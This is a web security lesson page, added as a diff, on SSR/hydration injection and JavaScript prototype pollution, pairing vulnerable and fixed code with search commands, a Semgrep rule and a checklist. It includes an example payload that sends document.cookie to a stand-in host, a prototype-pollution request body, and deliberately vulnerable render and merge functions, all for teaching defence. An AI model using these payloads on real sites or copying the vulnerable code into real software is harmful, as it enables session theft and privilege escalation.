@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>SSR/Hydration Issues &amp; Prototype Pollution — Sentinel</title>
+  <meta name="description" content="Two modern JavaScript hazards: injection through server-side rendering and hydration, and prototype pollution that silently mutates every object." />
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%2322d3ee' d='M12 2 4 5v6c0 5 3.4 8.5 8 11 4.6-2.5 8-6 8-11V5z'/%3E%3C/svg%3E" />
+  <link rel="stylesheet" href="../assets/theme.css" />
+</head>
+<body data-page="lesson" data-lesson="ssr-prototype-pollution">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header id="appbar"></header>
+
+  <div class="layout">
+    <aside id="sidebar" class="sidebar" aria-label="Course navigation"></aside>
+
+    <main id="main" class="doc">
+      <nav id="breadcrumb" aria-label="Breadcrumb"></nav>
+      <div class="doc-head">
+        <h1>SSR/Hydration Issues &amp; Prototype Pollution</h1>
+        <div id="lesson-meta"></div>
+      </div>
+
+      <article class="prose">
+        <section id="tldr">
+          <p class="lead"><strong>Modern JavaScript apps render twice and merge objects constantly — and both habits leak.</strong> Server-side rendering (SSR) bakes data into HTML that the browser trusts and re-runs during <em>hydration</em>, turning a data field into a script sink. Prototype pollution goes deeper: one crafted key in an object merge writes to <code>Object.prototype</code>, and suddenly <em>every</em> object in the process carries an attacker-chosen property. Both bugs are quiet, both are common in the npm ecosystem, and both are fixable once you learn to see the shape.</p>
+        </section>
+
+        <section id="how-it-works">
+          <h2>How it works</h2>
+          <p>These are two distinct weaknesses that share a habitat — the isomorphic JavaScript app — so we treat them together.</p>
+
+          <h3>SSR &amp; hydration: the same data, rendered twice</h3>
+          <p>An SSR framework (Next.js, Nuxt, SvelteKit, Remix) runs your component code on the <em>server</em>, produces HTML, and ships it to the browser for a fast first paint. To make that HTML interactive, the server also serializes the component's state into the page — usually a JSON blob in a <code>&lt;script&gt;</code> — and the client "hydrates": it re-runs the components and reuses that state. The state has crossed a trust boundary from server memory into HTML text and back into a live object.</p>
+          <p>The classic mistake is embedding that state without treating it as text. Consider a server that injects user-controlled data into the page:</p>
+          <div class="code" data-lang="html">
+            <div class="code-bar"><span class="lang">html</span></div>
+            <pre><code>&lt;script&gt;window.__DATA__ = {"name":"<span>alice</span>"}&lt;/script&gt;</code></pre>
+          </div>
+          <p>If <code>name</code> is <code>&lt;/script&gt;&lt;script&gt;fetch('//evil/'+document.cookie)&lt;/script&gt;</code>, string interpolation closes the tag early and the attacker's script runs. This is stored/reflected <a href="xss.html">XSS</a>, but the SSR pipeline hides it: the sink is a serialized state blob, not an obvious <code>innerHTML</code>. Hydration adds a second sink — frameworks that hydrate <code>dangerouslySetInnerHTML</code>, <code>v-html</code>, or <code>@html</code> from server data run that markup on the client too.</p>
+
+          <h3>Prototype pollution: writing to the parent of every object</h3>
+          <p>In JavaScript, almost every object inherits from <code>Object.prototype</code>. Look up <code>obj.toString</code> and the engine walks the prototype chain until it finds it. Now the crucial fact: the strings <code>"__proto__"</code>, <code>"constructor"</code>, and <code>"prototype"</code> are live handles onto that chain. If code takes an attacker-controlled <em>key</em> and assigns through it, the attacker can reach the shared prototype.</p>
+          <div class="code" data-lang="javascript">
+            <div class="code-bar"><span class="lang">javascript</span></div>
+            <pre><code>const o = {};
+o["__proto__"]["polluted"] = "yes";   // via a naive deep-merge
+({}).polluted;                        // =&gt; "yes"  ← every object now has it</code></pre>
+          </div>
+          <p>That single write mutates the prototype that <em>all</em> objects share. The damage depends on a <strong>gadget</strong>: some later code that reads a property it assumes is absent. Pollute <code>isAdmin</code> and an authorization check that does <code>if (user.isAdmin)</code> on a plain object passes. Pollute a template engine's option that defaults from the prototype and you can reach <a href="ssti.html">server-side template injection</a> or, in some libraries, remote code execution. Prototype pollution is rarely the whole exploit — it is the primitive that arms a gadget already in your dependencies.</p>
+          <div class="callout note">
+            <div class="callout-title">Both bugs are a trust-boundary failure</div>
+            SSR injection is untrusted <strong>data</strong> reaching an HTML/JS <strong>sink</strong> without encoding. Prototype pollution is an untrusted <strong>key</strong> reaching a property-assignment sink without filtering. Same lens as every injection bug — see <a href="trust-boundaries.html">Trust Boundaries</a> — just less obvious sinks.
+          </div>
+        </section>
+
+        <section id="lab">
+          <h2>In code: vulnerable → fixed</h2>
+          <p>Train your eye on two shapes: <strong>server data interpolated into markup</strong>, and <strong>an attacker-controlled key used to index an assignment</strong>.</p>
+
+          <h3>SSR state injection (Express + manual HTML)</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">render.js</span><span class="lang">javascript</span></div>
+              <pre><code>app.get("/p/:id", async (req, res) =&gt; {
+  const state = await load(req.params.id);   // contains user text
+  res.send(`&lt;div id="app"&gt;&lt;/div&gt;
+    &lt;script&gt;window.__STATE__ = ${JSON.stringify(state)}&lt;/script&gt;`);
+});</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">render.js</span><span class="lang">javascript</span></div>
+              <pre><code>import serialize from "serialize-javascript";  // escapes for HTML
+
+app.get("/p/:id", async (req, res) =&gt; {
+  const state = await load(req.params.id);
+  res.send(`&lt;div id="app"&gt;&lt;/div&gt;
+    &lt;script&gt;window.__STATE__ = ${serialize(state)}&lt;/script&gt;`);
+});</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> <code>JSON.stringify</code> written straight inside a <code>&lt;script&gt;</code> template. Plain <code>JSON.stringify</code> does <em>not</em> escape <code>&lt;/script&gt;</code>, <code>&lt;!--</code>, or <code>U+2028/2029</code>, so a string field can break out of the tag. Use a serializer that escapes HTML-significant characters (<code>serialize-javascript</code>, or your framework's built-in state serializer).</div>
+
+          <h3>Hydrating server HTML into the DOM (React)</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">Bio.jsx</span><span class="lang">jsx</span></div>
+              <pre><code>function Bio({ user }) {
+  // user.bioHtml came from the DB / an API — untrusted
+  return &lt;div dangerouslySetInnerHTML={{ __html: user.bioHtml }} /&gt;;
+}</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">Bio.jsx</span><span class="lang">jsx</span></div>
+              <pre><code>import DOMPurify from "isomorphic-dompurify";
+
+function Bio({ user }) {
+  const clean = DOMPurify.sanitize(user.bioHtml);
+  return &lt;div dangerouslySetInnerHTML={{ __html: clean }} /&gt;;
+}
+// Better still: render user.bio as text and drop the raw HTML entirely.</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> <code>dangerouslySetInnerHTML</code>, Vue <code>v-html</code>, or Svelte <code>{'{@html …}'}</code> fed by anything that traces back to user input or an external API. The <code>dangerously</code> prefix is the framework begging you to check. Sanitize with a maintained library, and prefer rendering plain text. See <a href="xss.html">XSS</a>.</div>
+
+          <h3>Prototype pollution via a deep merge</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">merge.js</span><span class="lang">javascript</span></div>
+              <pre><code>function merge(target, src) {
+  for (const key in src) {
+    if (typeof src[key] === "object" &amp;&amp; src[key]) {
+      target[key] = target[key] || {};
+      merge(target[key], src[key]);   // recurses through __proto__
+    } else {
+      target[key] = src[key];
+    }
+  }
+  return target;
+}
+merge({}, JSON.parse(req.body));   // body: {"__proto__":{"isAdmin":true}}</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">merge.js</span><span class="lang">javascript</span></div>
+              <pre><code>const BLOCKED = new Set(["__proto__", "constructor", "prototype"]);
+
+function merge(target, src) {
+  for (const key of Object.keys(src)) {
+    if (BLOCKED.has(key)) continue;           // reject dangerous keys
+    if (src[key] &amp;&amp; typeof src[key] === "object") {
+      target[key] = target[key] ?? Object.create(null);
+      merge(target[key], src[key]);
+    } else {
+      target[key] = src[key];
+    }
+  }
+  return target;
+}</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a recursive copy/merge/set that indexes <code>target[key]</code> where <code>key</code> comes from parsed input, with <em>no</em> check against <code>__proto__</code>/<code>constructor</code>/<code>prototype</code>. This is the exact shape that put CVEs into <code>lodash.merge</code>, <code>jQuery.extend</code>, and dozens of config libraries. Reject the keys, iterate with <code>Object.keys</code> (not <code>for…in</code>), and build maps with <code>Object.create(null)</code>.</div>
+        </section>
+
+        <section id="finding">
+          <h2>Finding it in a source review</h2>
+          <p>Two separate sink hunts. For SSR, find where server data enters markup. For pollution, find where an untrusted key indexes an assignment. See <a href="taint-mapping.html">Taint Mapping</a> for walking source to sink.</p>
+
+          <h4>1. Inventory the sinks</h4>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code># SSR / hydration sinks: raw HTML injection points
+rg -n "dangerouslySetInnerHTML|v-html|@html|JSON\.stringify.*&lt;/?script|innerHTML\s*=" --type-add 'web:*.{js,ts,jsx,tsx,vue,svelte}' -tweb
+
+# Prototype-pollution sinks: dynamic key writes + risky merges
+rg -n "\[[^]]*\]\s*=|for\s*\(.*\bin\b|deepMerge|\bmerge\(|_\.merge|_\.set|_\.defaultsDeep|extend\(" --type-add 'web:*.{js,ts}' -tweb</code></pre>
+          </div>
+
+          <h4>2. Flag the dangerous shapes</h4>
+          <div class="table-wrap">
+            <table>
+              <thead><tr><th>Shape</th><th>Example</th><th>Verdict</th></tr></thead>
+              <tbody>
+                <tr><td>Raw HTML from data</td><td><code>dangerouslySetInnerHTML={{__html:x}}</code></td><td class="diff-advanced">Sink — sanitize or use text</td></tr>
+                <tr><td>State in a script tag</td><td><code>`&lt;script&gt;…${JSON.stringify(s)}`</code></td><td class="diff-advanced">Breaks out of tag — use HTML-safe serializer</td></tr>
+                <tr><td>Merge / recursive set</td><td><code>deepMerge(dst, userInput)</code></td><td class="diff-core">Check for <code>__proto__</code> guard</td></tr>
+                <tr><td>Dynamic key write</td><td><code>obj[req.body.k] = v</code></td><td class="diff-core">Guard the key against 3 forbidden names</td></tr>
+                <tr><td><code>Object.create(null)</code> map</td><td>lookup table with no prototype</td><td class="diff-intro">Safe by construction</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h4>3. Encode the pattern as a Semgrep rule</h4>
+          <p>This flags a merge/assign that indexes with an unfiltered dynamic key — the prototype-pollution shape:</p>
+          <div class="code" data-lang="yaml">
+            <div class="code-bar"><span class="file">proto-pollution.yml</span><span class="lang">yaml</span></div>
+            <pre><code>rules:
+  - id: js-prototype-pollution-assign
+    languages: [javascript, typescript]
+    severity: ERROR
+    message: &gt;
+      Dynamic property write with a key from an object/loop. If the key
+      can be "__proto__" or "constructor", this pollutes Object.prototype.
+      Reject those keys or use a Map / Object.create(null).
+    patterns:
+      - pattern: $OBJ[$KEY] = $VAL
+      - pattern-not-inside: |
+          if (($KEY === "__proto__" || ...)) { ... }
+      - metavariable-pattern:
+          metavariable: $KEY
+          patterns:
+            - pattern-not: "..."   # ignore constant string keys</code></pre>
+          </div>
+          <p>Semgrep also ships a maintained <code>javascript.lang.security</code> ruleset covering <code>dangerouslySetInnerHTML</code> and prototype-pollution sinks. Run <code>semgrep --config p/xss --config p/javascript</code> in CI, and see <a href="semgrep.html">Writing Semgrep Rules</a> to add taint mode.</p>
+        </section>
+
+        <section id="fixing">
+          <h2>Fixing it</h2>
+          <ul>
+            <li><strong>SSR: serialize with an HTML-aware serializer.</strong> Never write <code>JSON.stringify</code> directly into a <code>&lt;script&gt;</code>. Use <code>serialize-javascript</code>, your framework's state serializer, or embed the JSON in a <code>&lt;script type="application/json"&gt;</code> tag and read it with <code>JSON.parse(el.textContent)</code> — a data island the browser never executes.</li>
+            <li><strong>Hydration: sanitize or avoid raw HTML.</strong> Prefer text rendering. If you must render HTML, sanitize with a maintained library (<code>DOMPurify</code>) on the same side that produces the markup, and layer a <a href="clickjacking-csp.html">Content Security Policy</a> so an escaped payload still cannot load attacker scripts.</li>
+            <li><strong>Pollution: reject the three keys, everywhere.</strong> Any function that copies keys from input must skip <code>__proto__</code>, <code>constructor</code>, and <code>prototype</code>. Iterate with <code>Object.keys</code>/<code>Object.entries</code>, never bare <code>for…in</code>.</li>
+            <li><strong>Pollution: remove the prototype.</strong> Use <code>Object.create(null)</code> or a <code>Map</code> for any structure keyed by untrusted names — there is no prototype to pollute. In Node, <code>--disable-proto=delete</code> and <code>Object.freeze(Object.prototype)</code> are hard backstops.</li>
+            <li><strong>Validate the schema.</strong> Parse request bodies against a strict schema (Zod, Ajv, <code>joi</code>) that only allows known keys, so a merge never sees <code>__proto__</code> at all. See <a href="deserialization.html">Deserialization</a> for why untyped object graphs from the wire are dangerous.</li>
+          </ul>
+          <div class="callout danger">
+            <div class="callout-title">Broken "fix": deleting <code>__proto__</code> from the JSON string</div>
+            Stripping the literal text <code>"__proto__"</code> from the request body, or checking only that one key, misses the other paths. <code>constructor.prototype</code> reaches the same object, and a JSON parser will happily produce a <code>__proto__</code> key that your regex on the raw string never saw (encodings, nested position). And guarding <em>one</em> merge function leaves every other merge in your dependency tree exposed. The durable fixes are prototype-free objects, schema validation, and a frozen prototype — not string blocklists.
+          </div>
+        </section>
+
+        <section id="real-world">
+          <h2>Real-world</h2>
+          <p>Prototype pollution is catalogued as <a href="https://cwe.mitre.org/data/definitions/1321.html" target="_blank" rel="noopener">CWE-1321</a> (Improperly Controlled Modification of Object Prototype Attributes). Both hazards in this lesson land under OWASP <strong>A03:2021 – Injection</strong> — SSR/hydration is injection into an HTML/JS interpreter, and pollution is injection of object keys.</p>
+          <ul>
+            <li><strong>lodash</strong>, one of the most-downloaded npm packages ever, shipped multiple prototype-pollution advisories in <code>merge</code>, <code>set</code>, and <code>defaultsDeep</code> (notably the CVE-2019-10744 <code>defaultsDeep</code> issue). Because lodash is a transitive dependency of thousands of packages, a single library bug polluted a huge slice of the ecosystem — the pattern you should assume lives in your <code>node_modules</code>.</li>
+            <li><strong>jQuery</strong>'s <code>$.extend(true, …)</code> deep-merge was vulnerable to prototype pollution (CVE-2019-11358), showing the same recursive-merge shape predates modern SSR frameworks by years.</li>
+            <li>Security researchers have repeatedly chained prototype pollution into <strong>remote code execution</strong> in Node apps by polluting options that template engines, child-process spawners, or config loaders read from the prototype — the pollution is the primitive, a gadget in a dependency is the payload. This is why "it only sets a boolean" is not a safe conclusion.</li>
+          </ul>
+        </section>
+
+        <section id="quiz">
+          <h2>Self-check</h2>
+          <details class="quiz">
+            <summary>Why is embedding server state with plain <code>JSON.stringify</code> inside a <code>&lt;script&gt;</code> tag unsafe?</summary>
+            <div class="answer"><code>JSON.stringify</code> produces valid JSON, but JSON is not HTML-safe. A string value containing <code>&lt;/script&gt;</code> closes the tag, and the browser's HTML parser (which runs before any JS) then treats whatever follows as new markup — including an attacker <code>&lt;script&gt;</code>. <code>U+2028</code>/<code>U+2029</code> can also break the script. Use a serializer that escapes those sequences (e.g. <code>serialize-javascript</code>), or put the data in a non-executable <code>&lt;script type="application/json"&gt;</code> island.</div>
+          </details>
+          <details class="quiz">
+            <summary>A merge only ever sets a boolean flag from user input. Why still treat prototype pollution as high severity?</summary>
+            <div class="answer">Because the write does not land on <em>your</em> object — it can land on <code>Object.prototype</code>, which every object inherits from. That turns into an exploit through a <strong>gadget</strong> elsewhere: an auth check reading <code>user.isAdmin</code> on a plain object, or a library that reads a config/option default from the prototype and reaches command execution. You cannot bound the impact by looking at the merge alone; the impact lives in code you did not write.</div>
+          </details>
+          <details class="quiz">
+            <summary>Which is the more robust fix for a lookup keyed by untrusted names: a blocklist of forbidden keys, or <code>Object.create(null)</code>?</summary>
+            <div class="answer"><code>Object.create(null)</code> (or a <code>Map</code>) is more robust: the object has <em>no</em> prototype, so there is nothing to pollute and nothing to inherit — the vulnerability is removed by construction. A blocklist works but is fragile: it must cover <code>__proto__</code>, <code>constructor</code>, and <code>prototype</code>, be applied at every merge site, and survive future refactors. Use both where you can; rely on the prototype-free structure as the primary defense.</div>
+          </details>
+        </section>
+
+        <section id="checklist">
+          <h2>Review checklist</h2>
+          <ul class="checklist interactive" data-checklist>
+            <li><span>Server state embedded in HTML uses an HTML-safe serializer or a <code>&lt;script type="application/json"&gt;</code> island, never bare <code>JSON.stringify</code> in a <code>&lt;script&gt;</code>.</span></li>
+            <li><span>Every <code>dangerouslySetInnerHTML</code>, <code>v-html</code>, and <code>{@html}</code> is fed only sanitized or trusted content — user data is rendered as text by default.</span></li>
+            <li><span>All deep-merge / deep-set / recursive-copy functions reject <code>__proto__</code>, <code>constructor</code>, and <code>prototype</code> keys.</span></li>
+            <li><span>Object copies iterate with <code>Object.keys</code>/<code>entries</code>, not bare <code>for…in</code>, and dynamic-key writes guard the key.</span></li>
+            <li><span>Structures keyed by untrusted names use <code>Object.create(null)</code> or a <code>Map</code>.</span></li>
+            <li><span>Request bodies are validated against a strict schema that only permits known keys.</span></li>
+            <li><span>Dependencies with known prototype-pollution advisories (lodash, jQuery, merge libs) are patched; a CSP backstops any hydration XSS.</span></li>
+          </ul>
+        </section>
+
+        <section id="takeaways">
+          <h2>Key takeaways</h2>
+          <ul>
+            <li>SSR/hydration bugs are <a href="xss.html">XSS</a> with hidden sinks: server data becomes executable HTML/JS unless it is HTML-escaped on the way into the page.</li>
+            <li>Prototype pollution is a single write to <code>Object.prototype</code> that changes every object; its impact is realized by a <strong>gadget</strong> in code you may not own.</li>
+            <li>The universal tells: <code>JSON.stringify</code> in a script tag, <code>dangerouslySetInnerHTML</code> from data, and a recursive merge with no <code>__proto__</code> guard.</li>
+            <li>Prefer defenses that remove the class: HTML-safe serializers, prototype-free objects, and strict schema validation — not string blocklists.</li>
+            <li>Assume the vulnerable merge already lives in your <code>node_modules</code>; keep <a href="frontend-supply-chain.html">dependencies</a> patched.</li>
+          </ul>
+          <p class="dim">Further reading: <a href="https://cwe.mitre.org/data/definitions/1321.html" target="_blank" rel="noopener">CWE-1321</a> · <a href="https://owasp.org/Top10/A03_2021-Injection/" target="_blank" rel="noopener">OWASP A03:2021</a> · <a href="https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP Prototype Pollution Prevention Cheat Sheet</a> · <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP XSS Prevention Cheat Sheet</a></p>
+        </section>
+      </article>
+
+      <div id="complete-bar"></div>
+      <div id="pager"></div>
+      <div id="related"></div>
+    </main>
+
+    <nav id="toc" class="toc" aria-label="On this page"></nav>
+  </div>
+
+  <script src="../assets/curriculum.js"></script>
+  <script src="../assets/search-index.js" onerror="this.dataset.missing=1"></script>
+  <script src="../assets/app.js"></script>
+</body>
+</html>
